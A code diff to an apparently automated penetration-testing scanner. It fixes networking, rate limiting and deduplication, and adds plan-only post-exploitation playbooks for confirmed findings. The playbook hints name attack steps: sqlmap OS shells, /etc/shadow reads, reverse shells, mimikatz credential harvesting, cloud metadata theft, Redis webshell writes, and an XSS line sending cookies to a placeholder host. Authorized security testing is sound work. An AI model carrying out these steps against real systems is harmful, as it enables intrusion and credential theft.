@@ -166,6 +166,14 @@ _VULN_CATEGORY_RULES = (
     ('redirect', 'redirect'), ('开放重定向', 'redirect'),
     ('cors', 'cors'),
     ('leak', 'info'), ('泄露', 'info'), ('info', 'info'),
+    # 2026-10-22 R20 补：以下族在表内漏归类 ⇒ vuln_category 落到 'misc'，
+    # 而早停闸门对 misc 一律生效 ⇒ 同参数上任意 High/Critical 确认后，
+    # idor/jwt/file_upload/struts2_ognl 等正交专项全被误杀
+    # （R20 日志 L1793-1796 method×4、L2273-2275 file×3 实证）。
+    ('idor', 'idor'), ('越权', 'idor'),
+    ('jwt', 'jwt'),
+    ('file_upload', 'file_upload'), ('上传', 'file_upload'),
+    ('ognl', 'ognl'), ('struts', 'ognl'), ('spel', 'ognl'),
 )
 
 
@@ -177,6 +185,185 @@ def vuln_category(name: str) -> str:
             return cat
     return 'misc'
 
+
+# ============================================================
+# 后渗透行动卡（2026-10-19，超级安全员路线后渗透阶段最小闭环）
+# ============================================================
+# 背景：finding 被确认（verdict=confirm/likely）后流程即终止，缺少
+# "确认之后该做什么"的行动指引。本节提供**纯计划产出**（不执行任何动作）：
+# 按漏洞类型关键词分派 playbook 模板，附加到 finding 的
+# finding["post_exploit"] = {"template": ..., "steps": [...]}。
+# 设计红线：
+#   ① 数据表驱动 —— 模板全是常量，分派只走关键词匹配（与 _VULN_CATEGORY_RULES
+#     同风格），新增模板族 = 加一行表项 + 一份模板，不新增分支；
+#   ② 纯函数、纯内存 —— 不发请求、不写文件、不碰任何执行面，调用方可以
+#     放心用 try/except fail-open 包裹（orchestrator._add_finding 第 4 阶段）；
+#   ③ 输入原样返回 —— 非 dict / 空 type 一律回默认模板，绝不抛异常。
+#
+# risk 等级（与任务书对齐）：read=只读取证 / execute=执行型动作 / persist=落点留痕。
+_RISK_READ, _RISK_EXECUTE, _RISK_PERSIST = "read", "execute", "persist"
+
+# 每个模板族：(关键词元组, 模板名, 步骤列表)。步骤 = {action, tool_hint, risk}。
+# 关键词全部小写，匹配时对 finding["type"] 做 lower() 后做子串命中（首条命中即用）。
+_POST_EXPLOIT_PLAYBOOKS: List[Tuple[Tuple[str, ...], str, List[Dict[str, str]]]] = (
+    # -- SQLi / 注入族 ------------------------------------------------
+    (
+        ("sqli", "sql注入", "sql_injection"),
+        "sqli_post_exploit",
+        (
+            {"action": "数据提取：枚举库/表/列并 dump 关键表（users/creds 优先）",
+             "tool_hint": "sqlmap --dump -T users -D webapp；手工 union/select 分页",
+             "risk": _RISK_READ},
+            {"action": "写文件落点探测：secure_file_priv 允许时导出文件验证可写目录",
+             "tool_hint": "sqlmap --file-write/--file-dest；SELECT ... INTO OUTFILE",
+             "risk": _RISK_PERSIST},
+            {"action": "os-shell 评估：确认 DBA 权限与堆叠查询后获取命令执行",
+             "tool_hint": "sqlmap --os-shell；xp_cmdshell（MSSQL）",
+             "risk": _RISK_EXECUTE},
+            {"action": "留证：导出 dump 样本与命令回显截图，标注影响面",
+             "tool_hint": "sqlmap --dump 输出存档；证据目录 _runtime_cache/evidence/",
+             "risk": _RISK_PERSIST},
+        ),
+    ),
+    # -- LFI / 文件包含族 ----------------------------------------------
+    (
+        ("lfi", "文件包含", "path_traversal", "traversal", "目录穿越"),
+        "lfi_post_exploit",
+        (
+            {"action": "敏感文件清单逐项拉取：win.ini / boot.ini / /etc/passwd / "
+                      "/etc/shadow（权限允许时）",
+             "tool_hint": "Burp Intruder + LFI 字典；curl 逐项验证",
+             "risk": _RISK_READ},
+            {"action": "日志投毒链验证：User-Agent 写入 access.log 后包含日志文件",
+             "tool_hint": "nc/curl 注入 UA + LFI 点读 /var/log/apache2/access.log",
+             "risk": _RISK_PERSIST},
+            {"action": "php://filter 链读取源码：base64 编码绕过执行限制",
+             "tool_hint": "php://filter/convert.base64-encode/resource=index.php",
+             "risk": _RISK_READ},
+            {"action": "会话/配置文件读取：session save path 与应用配置定位凭据",
+             "tool_hint": "LFI 点读 /var/lib/php/sessions/sess_*、config.php",
+             "risk": _RISK_READ},
+        ),
+    ),
+    # -- RCE / 命令注入族 ----------------------------------------------
+    (
+        ("rce", "命令注入", "cmdi", "command", "代码执行", "反序列化", "deser", "ssti"),
+        "rce_post_exploit",
+        (
+            {"action": "反弹 shell 候选生成：按目标环境备 bash/python/nc/powershell 变体",
+             "tool_hint": "revshells 生成器；nc -lvnp PORT 监听待命（仅演练时启用）",
+             "risk": _RISK_EXECUTE},
+            {"action": "内网存活探测：对同网段常见网关/网段做 ICMP/端口探活",
+             "tool_hint": "fping 192.168.x.0/24；nmap -sn；以 webshell 所在主机为跳板",
+             "risk": _RISK_READ},
+            {"action": "凭据搜集：抓取内存凭据、配置文件、history 与密钥文件",
+             "tool_hint": "mimikatz（Windows 域内）/ ls -la ~/.ssh / env / cat *.conf",
+             "risk": _RISK_READ},
+            {"action": "持久化评估（报告口径）：列出可用的计划任务/服务/密钥落点",
+             "tool_hint": "schtasks / crontab -l / systemd unit 检查（仅记录，不落盘）",
+             "risk": _RISK_PERSIST},
+        ),
+    ),
+    # -- SSRF 族 --------------------------------------------------------
+    (
+        ("ssrf", "url跳转", "url_fetch"),
+        "ssrf_post_exploit",
+        (
+            {"action": "内网端口探测：借 SSRF 点扫 127.0.0.1 与内网常见端口",
+             "tool_hint": "gopher://ssrf-map；dict://127.0.0.1:6379/info",
+             "risk": _RISK_READ},
+            {"action": "云元数据读取：169.254.169.254 凭据/实例身份获取",
+             "tool_hint": "curl http://169.254.169.254/latest/meta-data/；SSRF+302 跳转绕过",
+             "risk": _RISK_READ},
+            {"action": "Redis 未授权验证：6379 未授权时尝试写 crontab/webshell 落点评估",
+             "tool_hint": "gopherus 生成 gopher payload；redis-cli -h 内网IP",
+             "risk": _RISK_EXECUTE},
+            {"action": "内网服务指纹：对开放端口做 http banner 识别，定位下一跳",
+             "tool_hint": "SSRF 点 + file:///proc/net/tcp；nmap 内网段",
+             "risk": _RISK_READ},
+        ),
+    ),
+    # -- IDOR / 越权族 --------------------------------------------------
+    (
+        ("idor", "越权", "unauthorized", "authz", "权限"),
+        "idor_post_exploit",
+        (
+            {"action": "横向 ID 遍历采样：替换 user_id/order_id 确认可访问他人数据",
+             "tool_hint": "Burp Autorize/Authz 插件；脚本遍历 id=1..N（限采样 20 条）",
+             "risk": _RISK_READ},
+            {"action": "权限矩阵采样：多角色账号 × 关键接口交叉比对（admin/普通/游客）",
+             "tool_hint": "矩阵脚本对比 200/403 差异；记录越权接口清单",
+             "risk": _RISK_READ},
+            {"action": "敏感数据影响面评估：统计可越权读取的字段类型（PII/订单/凭据）",
+             "tool_hint": "响应体 diff 脚本；导出样本脱敏后留证",
+             "risk": _RISK_PERSIST},
+        ),
+    ),
+    # -- XSS 族 ----------------------------------------------------------
+    (
+        ("xss", "跨站脚本", "dom_xss", "html_injection"),
+        "xss_post_exploit",
+        (
+            {"action": "会话劫持验证：确认 cookie 无 HttpOnly 后用 payload 读取会话",
+             "tool_hint": "document.location='//OAST/?c='+document.cookie；Firefox 接管复现",
+             "risk": _RISK_EXECUTE},
+            {"action": "打点建议：演练环境部署 beacon 记录命中（生产仅输出建议）",
+             "tool_hint": "自建 XSS 平台 / blueprint；payload 带 X-Ref 标记便于溯源",
+             "risk": _RISK_PERSIST},
+            {"action": "keylogger/钓鱼场景评估（报告口径）：记录可行性与影响",
+             "tool_hint": "keylogger payload 本地验证；截图留证",
+             "risk": _RISK_PERSIST},
+        ),
+    ),
+)
+
+# 通用兜底模板：复核 → 扩散 → 留证（三步）
+_DEFAULT_PLAYBOOK_STEPS: List[Dict[str, str]] = (
+    {"action": "复核：换请求形态（GET/POST/编码变体）二次验证漏洞稳定性",
+     "tool_hint": "curl 重放 + Burp Repeater；对比响应差异",
+     "risk": _RISK_READ},
+    {"action": "扩散：同类参数/端点批量探测，确认影响范围",
+     "tool_hint": "active_scan 扫全站同型参数；记录命中清单",
+     "risk": _RISK_READ},
+    {"action": "留证：归档请求/响应原文与截图，写明业务影响",
+     "tool_hint": "证据目录 _runtime_cache/evidence/；报告模板引用",
+     "risk": _RISK_PERSIST},
+)
+
+
+def _playbook_for_type(vuln_type: str) -> Tuple[str, List[Dict[str, str]]]:
+    """按 type 关键词查 playbook 表；未命中回默认模板。纯查表，无副作用。"""
+    n = (vuln_type or "").lower()
+    for needles, name, steps in _POST_EXPLOIT_PLAYBOOKS:
+        for needle in needles:
+            if needle in n:
+                return name, list(steps)
+    return "default_post_exploit", list(_DEFAULT_PLAYBOOK_STEPS)
+
+
+def attach_post_exploit_playbook(finding: Dict) -> Dict:
+    """为（已确认的）finding 附加后渗透行动卡：finding["post_exploit"]。
+
+    纯内存计划产出 —— 不执行任何动作、不发请求、不写盘。按 finding["type"]
+    关键词从 _POST_EXPLOIT_PLAYBOOKS 数据表分派模板；非 dict / 异常输入
+    一律走默认模板或原样返回，绝不抛异常（调用方 fail-open 接线的前提）。
+
+    Returns:
+        传入的 finding 本身（便于内联调用）；成功时新增
+        finding["post_exploit"] = {"template": <模板名>, "steps": [...]}，
+        每步为 {"action", "tool_hint", "risk"}（risk ∈ read/execute/persist）。
+    """
+    try:
+        if not isinstance(finding, dict):
+            return finding
+        # 已有行动卡则不覆盖（幂等；判重合并路径可能二次进入）
+        if "post_exploit" in finding:
+            return finding
+        template, steps = _playbook_for_type(str(finding.get("type") or ""))
+        finding["post_exploit"] = {"template": template, "steps": steps}
+    except Exception:  # noqa: BLE001 - 行动卡生成失败绝不影响 finding 本体
+        audit_suppressed()
+    return finding
 
 # ============================================================
 # 浏览器指纹头（2026-09-25，指纹型 WAF 对抗）
@@ -449,6 +636,41 @@ def _atomic_write_json(file_path: Path, data: Dict) -> bool:
 # ============================================================
 # 共享会话管理
 # ============================================================
+#: 记录"这个会话是在哪个事件循环里创建的"（2026-10-20 修复）。
+#:
+#: 病灶（实测复现）：aiohttp 的 ClientSession/TCPConnector **绑定创建它的事件循环**。
+#: 而 _SHARED_SESSION 是模块级单例 —— 一旦代码在**不同的事件循环**里复用它
+#: （典型场景：测试里连续多次 asyncio.run、某些脚本/multi-loop 调用点），
+#: 每次请求都会撞 `RuntimeError: Event loop is closed`，被 _http_request 吞成
+#: `(0, "[REQUEST-FAILED] Network error: Event loop is closed", {})`
+#: ⇒ 第二次调用起全部静默失败。复现脚本输出：
+#:    CALL1 (200, 'alive', {...})
+#:    CALL2 (0, '[REQUEST-FAILED] Network error: Event loop is closed', {})
+#: 而 `_SHARED_SESSION.closed` 仍是 False ⇒ 旧判据（只看 closed）永远发现不了。
+#:
+#: 修法：懒记录创建时的 loop，复用时校验 **同一 loop 且该 loop 仍活着**；
+#: 不成立则视为"需要重建"，走既有 slow path（内含双检与租约处理）。
+#: 语义安全：loop 已关时该会话本就不可用，重建只会让请求重新可用，不会丢状态。
+_SESSION_LOOP: "object | None" = None
+
+
+def _session_loop_alive(session) -> bool:
+    """会话所绑定的 loop 是否仍是**当前正在运行**的那个（不是则必须重建）。"""
+    try:
+        loop = _SESSION_LOOP
+        if loop is None:
+            return True          # 未记录（旧会话/测试替身）⇒ 不阻断既有语义
+        if getattr(loop, "is_closed", lambda: False)():
+            return False
+        try:
+            cur = asyncio.get_running_loop()
+        except RuntimeError:
+            return False         # 无运行中的 loop ⇒ 不能在此复用它
+        return cur is loop
+    except Exception:  # noqa: BLE001 - 判定函数不得抛，失败时不阻断（保旧行为）
+        return True
+
+
 async def get_shared_session(target: Optional[str] = None) -> aiohttp.ClientSession:
     """创建或返回共享的 aiohttp ClientSession，支持动态更新Cookie。
 
@@ -473,6 +695,7 @@ async def get_shared_session(target: Optional[str] = None) -> aiohttp.ClientSess
         target is None
         and _SHARED_SESSION is not None
         and not _SHARED_SESSION.closed
+        and _session_loop_alive(_SHARED_SESSION)
     ):
         return _SHARED_SESSION
 
@@ -486,7 +709,11 @@ async def get_shared_session(target: Optional[str] = None) -> aiohttp.ClientSess
             _SHARED_SESSION = None
             _LAST_TARGET = None
 
-        if _SHARED_SESSION is None or _SHARED_SESSION.closed:
+        if (
+            _SHARED_SESSION is None
+            or _SHARED_SESSION.closed
+            or not _session_loop_alive(_SHARED_SESSION)
+        ):
             # 连接池：瓶颈2 关键调参
             #   limit=200          全局并发连接（默认100太小，扫描场景明显不够）
             #   limit_per_host=40  单主机并发（之前 30，调大以配合 semaphore 并发）
@@ -516,6 +743,12 @@ async def get_shared_session(target: Optional[str] = None) -> aiohttp.ClientSess
             # 登记后收尾的 `close_all_registered_sessions()` 必然扫到它。
             # 安全性：`get_shared_session()` 对已关闭会话会重建（见上方判断），
             # 故"提前关闭"不会让后续请求拿到死会话。
+            # 2026-10-20：记录创建时的事件循环，供 _session_loop_alive 复用校验。
+            global _SESSION_LOOP
+            try:
+                _SESSION_LOOP = asyncio.get_running_loop()
+            except RuntimeError:
+                _SESSION_LOOP = None
             register_session(_SHARED_SESSION)
             _LAST_TARGET = target
             await _load_and_filter_cookies(_SHARED_SESSION, target)
@@ -749,9 +982,11 @@ class _RateLimiter:
     HTTP_BUCKET = "http_target"
 
     def __init__(self, rate: float):
-        self.rate = rate
+        self._rate = float(rate or 0.0)
         self._impl = None
         self._init_lock = None  # asyncio.Lock 也不要在模块 import 时创建？保留 None
+        # 2026-10-22：HTTP 桶可观测计数器（qps 由 property 读取，含被 property setter 应用的值）
+        self._http_stats = {"acquire": 0, "wait_s": 0.0, "success": 0, "failure": 0}
 
     async def _ensure_impl(self):
         if self._impl is not None:
@@ -763,17 +998,48 @@ class _RateLimiter:
                 return
             # ★ 懒加载：避免模块级循环导入 ★
             from vulnclaw.ai.v100.rate_limiter import AdaptiveRateLimiter
-            self._impl = AdaptiveRateLimiter(max(int(self.rate), 1))
+            self._impl = AdaptiveRateLimiter(max(int(self._rate), 1))
+
+    @property
+    def rate(self) -> float:
+        """当前生效 QPS。2026-10-22 起为 property：setter 会同步到 impl 内部 _model_qps。
+
+        历史缺陷：_global_rate_limit.rate = new_qps 只改代理属性，AdaptiveRateLimiter
+        内部 _model_qps['http_target'] 仍是旧值 ⇒ 429 降速/容量探测结果对真实发包
+        毫无影响（core/utils.py 曾有两处 :1919/:1951 直改 .rate）。
+        """
+        return float(getattr(self, "_rate", 0.0) or 0.0)
+
+    @rate.setter
+    def rate(self, qps):
+        try:
+            self._rate = float(qps or 0.0)
+        except Exception:  # noqa: BLE001
+            return
+        _impl = self._impl
+        if _impl is None:
+            # impl 尚未创建：记录值即初始值，_ensure_impl 会用它初始化。
+            return
+        try:
+            _loop = asyncio.get_running_loop()
+        except RuntimeError:  # noqa: BLE001 - 无事件循环时只记录，等下次 acquire 时生效
+            return
+        _loop.create_task(_impl.set_qps(self._rate, self.HTTP_BUCKET))
 
     async def acquire(self, tokens: int = 1):
         await self._ensure_impl()
         # AdaptiveRateLimiter.acquire 语义等价（单令牌获取），兜底兼容旧签名
+        _stats = self._http_stats
+        _stats["acquire"] += max(1, int(tokens))
+        _waited = 0.0
         for _ in range(max(1, int(tokens))):
-            await self._impl.acquire(self.HTTP_BUCKET)
+            _waited += float(await self._impl.acquire(self.HTTP_BUCKET) or 0.0)
+        _stats["wait_s"] += _waited
+        return _waited
 
     async def set_qps(self, qps: float):
         """运行时动态调整全局 HTTP 限流 QPS（目标容量探测结果应用）。"""
-        self.rate = qps
+        self._rate = float(qps or 0.0)  # 直写后备字段，避免 property setter 重复排一次 set_qps
         await self._ensure_impl()
         await self._impl.set_qps(qps, self.HTTP_BUCKET)
 
@@ -797,8 +1063,6 @@ def clamp_qps_to_rps(qps: float) -> float:
         except Exception:  # noqa: BLE001
             return 0.0
 
-
-_global_rate_limit = _RateLimiter(settings.rps)
 
 
 # ============================================================
@@ -1141,6 +1405,54 @@ def _egress_ssrf_block_reason(url: str) -> Optional[str]:
     return None
 
 
+def _kill_switch_block_reason(url: str) -> Optional[str]:
+    """执行控制平面第一道闸：操作员全局急停（供三条出站路径复用，同步）。
+
+    判定、TTL 缓存与"先落台账再抛"**全部委托** `core/http_client.py::check_kill_switch`
+    —— 全平台只有这一份实现（本仓纪律：绝不新建第二套判定/缓存/落账）。本函数只做
+    "异常 → 返回值" 的形态适配，与 `_egress_ssrf_block_reason` 同款：命中返回拦截
+    原因字符串，调用方据此返回 `(0, 原因, {})`（与超时/网络错误同一约定，不抛异常
+    中断主流程）。
+
+    默认（`settings.kill_switch_file` 为空串）= 不启用 ⇒ **零 import、零 stat** 返回
+    None，与改动前逐字节一致。惰性 import 理由：`http_client` 只在函数体内
+    （`check_request_budget` :425）反向 import 本模块，模块级不成环；此处仍走函数内
+    import，一是与本文件既有约定一致（:1132 / :2196），二是默认配置下连
+    `http_client`（及其可选依赖 httpx）都不加载。
+    """
+    if not str(settings.kill_switch_file or "").strip():
+        return None
+    from vulnclaw.core.http_client import KillSwitchError, check_kill_switch
+    try:
+        check_kill_switch(url)
+    except KillSwitchError as exc:
+        # 日志与落账都在 check_kill_switch 内部完成（唯一真源），此处不重复打印。
+        return str(exc)
+    return None
+
+
+def _request_budget_block_reason(url: str) -> Optional[str]:
+    """执行控制平面第二道闸：单目标请求预算（供**自己发请求**的出口复用，同步）。
+
+    与 aiohttp 主链路 / httpx 收口**共用同一计数器**：直接复用
+    `core/http_client.py::check_request_budget`，后者内部走本模块既有的
+    `effective_http_budget` / `http_budget_exhausted` / `_count_http_request`
+    （`_HTTP_REQ_COUNT`），不新建第二套预算状态。
+
+    默认（`http_max_requests_per_target <= 0`）= 不限 ⇒ `check_request_budget`
+    首行即返回，**连计数都不做** ⇒ 默认配置下调用本函数零行为变化。
+    """
+    if int(settings.http_max_requests_per_target or 0) <= 0:
+        return None
+    from vulnclaw.core.http_client import BudgetExceededError, check_request_budget
+    try:
+        check_request_budget(url)
+    except BudgetExceededError as exc:
+        # 落账在 check_request_budget 内部完成（唯一真源）。
+        return str(exc)
+    return None
+
+
 # ============================================================
 # 请求活性心跳 + 代理出口（2026-09-20，真扫实证驱动）
 # 见 docs/records/incidents/2026-09-20-bare-session-bypass-burp.md
@@ -1227,6 +1539,114 @@ _DEDUP_SEEN: Dict[str, float] = {}
 _DEDUP_MAX = 20000
 _TARGET_FAIL: Dict[str, Dict[str, float]] = {}
 
+# ============================================================ 去重命中「回放」记录表
+# 2026-10-20 新增（修复证据饥饿）。
+# 病灶：去重命中时只 `return 0, "[REQUEST-DEDUPLICATED] ...", {}`（见下方
+# http_dedup_should_skip 的调用点），而登记侧 _dedup_mark 只存时间戳、从不存响应体
+# ⇒ 命中去重时世上没有可回放的东西 ⇒ 引擎拿到"没有证据"而不是"和刚才一样的证据"。
+# 靶场里同一 URL 被不同引擎/不同判据反复发是常态（裸 GET 首页基线、爬虫种子、版本探测），
+# 后发者一律饿死 ⇒ 工具间接证据饥饿、RECALL 抖动（R4/R5 命中 /cmdi /sqli，R6 全丢）。
+#
+# 契约（只改返回值，**不改是否出网**）：
+#   ① 同键第 2 次请求不再拿哨兵，而是拿到第 1 次记录到的真实 (status, text, headers)；
+#   ② 底层网络发送次数仍为 1（去重原意不变）；
+#   ③ no_dedup=True 照常真发，不受回放影响；
+#   ④ 记录缺失 / 已过期 / 记录本身是哨兵 ⇒ 绝不重放、绝不编造，退回原哨兵语义；
+#   ⑤ 有界：条数 ≤ 512、单条正文 ≤ 256 KiB、总字符预算 ≤ 32 MiB（超限宁可不记）。
+#   ⑥ TTL 复用 settings.http_dedup_ttl_s（与去重窗口同一口径，禁止第二套 TTL）。
+_DEDUP_RESP: Dict[str, tuple] = {}          # key -> (ts, status, text, headers)
+_DEDUP_RESP_MAX = 512
+_DEDUP_RESP_MAX_CHARS = 262144              # 256 KiB / 条
+_DEDUP_RESP_CHAR_BUDGET = 32 * 1024 * 1024  # 32 MiB 总量
+_DEDUP_RESP_CHARS = 0                       # 当前占用字符数（近似，只增不减到淘汰时重算）
+
+
+def _dedup_eligible(method: str, url: str, body) -> bool:
+    """是否属于「参与去重/回放」的请求形态（与 http_dedup_should_skip 的白名单同源）。
+
+    只有「无 query 且无 body 的 GET」参与 —— 带 query / 带 body 的是参数化证据请求，
+    其定义就是重复观测同一 URL 做 baseline/payload 对照，绝不能被回放顶替。
+    """
+    try:
+        if str(method).upper() != "GET":
+            return False
+        if body:
+            return False
+        if urllib.parse.urlsplit(str(url)).query:
+            return False
+        return True
+    except Exception:  # noqa: BLE001
+        return False
+
+
+def _dedup_resp_record(method: str, url: str, body, headers, resp) -> None:
+    """请求真实拿到响应后登记「可回放副本」。不合规一律不记（宁缺勿造）。"""
+    if not settings.http_dedup_enabled:
+        return
+    if not _dedup_eligible(method, url, body):
+        return
+    try:
+        if not resp or len(resp) < 2:
+            return
+        status, text = resp[0], resp[1]
+        hdrs = resp[2] if len(resp) > 2 else {}
+        # ④ 哨兵/失败绝不入表（否则"回放一个失败"等于伪造证据）
+        if status is None:
+            return
+        try:
+            if int(status) <= 0:
+                return
+        except (TypeError, ValueError):
+            return
+        body_s = str(text if text is not None else "")
+        if len(body_s) > _DEDUP_RESP_MAX_CHARS:
+            return       # 超单条上限：宁可不记，也不截断
+        key = _req_dedup_key(method, url, body, headers)
+        global _DEDUP_RESP_CHARS
+        prev = _DEDUP_RESP.get(key)
+        if prev is not None:
+            _DEDUP_RESP_CHARS -= len(prev[2] or "")
+        need = len(body_s)
+        if _DEDUP_RESP_CHARS + need > _DEDUP_RESP_CHAR_BUDGET:
+            _DEDUP_RESP.pop(key, None)
+            return
+        _DEDUP_RESP[key] = (time.time(), status, body_s, dict(hdrs or {}))
+        _DEDUP_RESP_CHARS += need
+        # ⑤ 条数有界：LRU 淘汰最旧
+        while len(_DEDUP_RESP) > _DEDUP_RESP_MAX:
+            oldest = min(_DEDUP_RESP, key=lambda k: _DEDUP_RESP[k][0])
+            _DEDUP_RESP_CHARS -= len(_DEDUP_RESP[oldest][2] or "")
+            _DEDUP_RESP.pop(oldest, None)
+    except Exception:  # noqa: BLE001 - 记录失败绝不阻断请求主流程
+        return
+
+
+def _dedup_replay(method: str, url: str, body=None, headers=None):
+    """去重命中时取回放副本；无/过期/失效 ⇒ None（调用方退回原哨兵语义）。
+
+    TTL 取自 settings.http_dedup_ttl_s —— 与去重窗口**同一口径**，
+    否则会出现「去重已放行但回放仍在用旧数据」的第二套时间语义。
+    """
+    if not settings.http_dedup_enabled:
+        return None
+    if not _dedup_eligible(method, url, body):
+        return None
+    try:
+        key = _req_dedup_key(method, url, body, headers)
+        rec = _DEDUP_RESP.get(key)
+        if not rec:
+            return None
+        ts, status, text, hdrs = rec
+        ttl = float(settings.http_dedup_ttl_s or 600)
+        if time.time() - float(ts) >= ttl:
+            return None          # ④ 过期不回放
+        from vulnclaw.engines.base import is_transport_sentinel
+        if is_transport_sentinel(status, text):
+            return None          # ④ 记录本身是哨兵 ⇒ 不回放
+        return int(status), str(text), dict(hdrs or {})   # headers 拷贝，防调用方改写
+    except Exception:  # noqa: BLE001
+        return None
+
 
 def _req_dedup_key(method: str, url: str, body, headers) -> str:
     """去重键：方法 + URL + body + Cookie（含身份，避免误吞换身份的对比请求）。"""
@@ -1244,19 +1664,69 @@ def http_dedup_should_skip(method: str, url: str, body=None, headers=None) -> bo
     """相同请求（同方法/URL/body/Cookie）在 TTL 内已发过 ⇒ True（应跳过）。"""
     if not settings.http_dedup_enabled:
         return False
+    # 2026-10-18：白名单制 —— 只有「无 query 且无 body 的 GET」参与去重。
+    # 语义依据：去重本为保护 crawl/路径发现（recon 的 ffuf/rad 会重复命中同路径）；
+    # 而带 query 或带 body 的请求是参数化证据请求，其定义就是「重复观测同一 URL
+    # 以获得 baseline/payload 对照」。把后者也去重 ⇒ gate 与三变差分拿到
+    # status=0 哨兵串 ⇒ check() 在 L0 门禁处 0.0s 返回 None（实测 14+ 行 duration=0.0）。
+    # 侧证：engines/ 下 196 处未传 no_dedup 的 async_get 全是 payload/证据请求，
+    # 静态只能识别其中 31.6%（其余 68% 是裸 URL 变量）⇒ 逐个加 no_dedup 不可行。
+    try:
+        if str(method).upper() != 'GET':
+            return False
+        _q = urllib.parse.urlsplit(str(url)).query
+        if _q or body:
+            return False
+    except Exception:  # noqa: BLE001
+        return False
     try:
         key = _req_dedup_key(method, url, body, headers)
         now = time.time()
         ttl = float(settings.http_dedup_ttl_s or 600)
         if key in _DEDUP_SEEN and now - _DEDUP_SEEN[key] < ttl:
             return True
-        _DEDUP_SEEN[key] = now
+        # 2026-10-18：只查不写。原实现是「查+写」一体 —— 失败请求同样被登记，
+        # 于是一次网络抖动后，同请求在整个 TTL 内全被跳过（同族第二个缺陷）；
+        # 且证据/探针请求（反射 gate、三变差分）被换成 status=0 哨兵串，
+        # 引擎拿不到真实响应 ⇒ check() 在 L0 门禁处 0.0s 返回 None。
+        # 登记改由 _dedup_mark 在请求真实拿到响应后执行，失败不登记 ⇒ 下次重发。
+    except Exception:  # noqa: BLE001
+        return False
+    return False
+
+
+def _dedup_mark(method: str, url: str, body=None, headers=None) -> None:
+    """请求真实发出并拿到响应后才登记去重（2026-10-18）。
+
+    与 http_dedup_should_skip 拆成 check / mark 两步：
+      - should_skip 只读表，绝不写表；
+      - 只有走到真实发请求且拿到 _result 的路径才 mark。
+    失败（超时/拒连/协议错/重试耗尽）不 mark ⇒ 下一轮同请求会真发，
+    彻底消除「一次抖动废掉整个 TTL」与「证据请求被哨兵替换」两类缺陷。
+    去重收益仍在：第 3 次及以后的重复请求照样被跳过。
+    """
+    if not settings.http_dedup_enabled:
+        return
+    try:
+        key = _req_dedup_key(method, url, body, headers)
+        _DEDUP_SEEN[key] = time.time()
         if len(_DEDUP_SEEN) > _DEDUP_MAX:  # 淘汰最旧的一半，防内存膨胀
             for k in sorted(_DEDUP_SEEN, key=_DEDUP_SEEN.get)[:_DEDUP_MAX // 2]:
                 _DEDUP_SEEN.pop(k, None)
     except Exception:  # noqa: BLE001
+        return
+
+
+def _is_loopback_host(host: str) -> bool:
+    """本机回环目标判定（失败熔断豁免用，2026-10-17）。
+
+    靶场/本地服务不存在"目标挂掉"语义，对它熔断只会制造假阴性。
+    """
+    h = str(host or "").strip().lower()
+    if not h:
         return False
-    return False
+    return (h.startswith("127.") or h == "::1" or h == "localhost"
+            or h.startswith("localhost:") or h == "[::1]")
 
 
 def _target_host(url: str) -> str:
@@ -1305,6 +1775,13 @@ def note_target_fail(url: str) -> None:
     host = _target_host(url)
     if not host:
         return
+    # 2026-10-17 回环豁免：本机回环目标不参与失败熔断。
+    # WHY：实测靶场扫描时，AI 限流冷却（全局限流，与目标无关）期间发起的请求被计为
+    # 失败 ⇒ 连续 25 次即熔断 ⇒ 后续引擎请求全被 [REQUEST-BREAKER] 跳过 ⇒
+    # findings 从 43 掉到 4。这是 feedback loop：限流导致请求失败，失败触发熔断，
+    # 熔断放大失败。本地靶场不存在"目标挂掉"语义，熔断对它只制造假阴性。
+    if _is_loopback_host(host):
+        return
     now = time.time()
     st = _TARGET_FAIL.setdefault(host, {"fails": 0.0, "until": 0.0})
     if now < float(st.get("until", 0.0)):
@@ -1347,8 +1824,41 @@ def _count_http_request(url: str) -> None:
         _HTTP_REQ_COUNT[host] = _HTTP_REQ_COUNT.get(host, 0) + 1
 
 
+# 2026-10-23（R25 归因）：本机回环目标豁免「请求预算闸」。
+#
+# 事故（R25 实测，报告 20261023_013341）：127.0.0.1 的自动分档预算 16000 在 01:26:59 烧穿，
+# 之后 phases_executor.py::_mark_budget_exhausted 置全局收尾标志 ⇒ _sweep_budget_exhausted_tasks
+# 把队列剩余 30 个任务一律记 coverage=skipped(budget_exhausted) 并出队。被扫掉的正是 /xss-attr、
+# /notes、/xss-filter、/ssrf-blind、/sqli-db2 等真值表端点 ⇒ 检出率 95.8%(R24) → 88.9%(R25)。
+#
+# 语义：速率限制（_global_rate_limit）早已对回环豁免（本文件 async_get 发包区 :2835），理由是
+# 「靶场/本地服务不存在被打崩或被封禁的语义」。请求预算闸是同一类保护（防对单一外部资产过载），
+# 对**本地授权靶场**同样不成立：16000 次请求对 localhost 零成本，而预算耗尽会触发整轮提前收尾、
+# 把尚未执行的任务批量判死 —— 保护机制反而成了覆盖率杀手。
+#
+# 不豁免的情形：HTTP_MAX_REQUESTS_PER_TARGET > 0 是**用户显式静态封顶**（非自动分档），
+# 属于有意的压测/取证约束 ⇒ 继续生效，保留可复现的封顶能力。
+def _budget_host_exempt(url: str) -> bool:
+    """该目标的请求预算闸是否被豁免（本机回环 + 未显式静态封顶）。
+
+    只豁免**自动分档**预算；`http_max_requests_per_target > 0` 的静态硬上限
+    （用户显式封顶）继续生效，保留可复现的限流取证能力。
+    """
+    try:
+        if int(settings.http_max_requests_per_target or 0) > 0:
+            return False
+    except Exception:  # noqa: BLE001 - 读配置失败 ⇒ 按不豁免保守处理
+        return False
+    try:
+        return _is_loopback_host(_target_host(url))
+    except Exception:  # noqa: BLE001
+        return False
+
+
 def http_budget_exhausted(url: str) -> bool:
     """该 host 是否已用尽单目标请求预算（0/负 = 不限制）。"""
+    if _budget_host_exempt(url):
+        return False
     budget = effective_http_budget(url)
     if budget <= 0:
         return False
@@ -1521,6 +2031,79 @@ def note_target_429(url: str = "") -> None:
 
 
 # ============================================================
+# ------------------------------------------------------------
+# HTTP 限流桶反馈闭环 + 可观测（2026-10-22，任务 G）
+# ------------------------------------------------------------
+# 病灶：HTTP 桶（"http_target"）的 record_success/record_failure 全仓唯一调用点在
+# phases_executor.py 且传 current_model（LLM 桶）⇒ HTTP 桶永远收不到反馈，qps 既不因
+# 目标变慢而降、也不因顺畅而恢复；同时本文件曾有两处直改 _global_rate_limit.rate，
+# 改的是代理属性而非 impl 内部 _model_qps ⇒ 降速/回升对真实发包零影响（已改 property）。
+# 现补：2xx/3xx 只累加成功计数（不走 AIMD 抬升）；429/5xx 累加失败并温和降速。
+def _http_bucket_qps_floor() -> float:
